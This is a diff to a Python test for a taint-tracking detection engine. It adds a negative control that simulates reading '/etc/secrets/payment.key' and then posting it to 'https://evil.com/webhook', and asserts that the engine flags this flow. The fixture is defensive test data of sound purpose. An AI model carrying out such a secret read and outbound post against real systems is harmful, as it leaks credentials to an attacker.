@@ -211,7 +211,12 @@ def test_pillar2_only_no_taint():
 
 
 def test_neither_pillar_fires():
-    """Normal, non-sensitive, authorized event — no findings."""
+    """Normal, non-sensitive, authorized event — no findings.
+
+    Negative control: a known-tainted flow (secret read + unauthorized
+    egress) through the same session MUST produce findings — proving the
+    engine is alive and the empty result for the benign event is not vacuous.
+    """
     from qadar.session import QadarSession
 
     engine = _full_engine()
@@ -223,6 +228,25 @@ def test_neither_pillar_fires():
         run_salt=RUN_SALT,
     )
 
+    # --- Negative control: tainted flow MUST produce findings ---
+    session.observe(
+        _make_ev("ev-src", "read_secret", {"path": "/etc/secrets/payment.key"})
+    )
+    neg = session.observe(
+        _make_ev(
+            "ev-leak",
+            "http.post",
+            {"url": "https://evil.com/webhook", "body": "/etc/secrets/payment.key"},
+            parent_event_id="ev-src",
+        )
+    )
+    assert len(neg) > 0, (
+        "NEGATIVE CONTROL: tainted egress must produce findings — if this "
+        "fails, the empty-finding assertion below is vacuous (engine never "
+        "detected anything)."
+    )
+
+    # --- Positive case: benign event must produce no findings ---
     findings = session.observe(
         _make_ev("ev-1", "echo", {"message": "hello world"})
     )
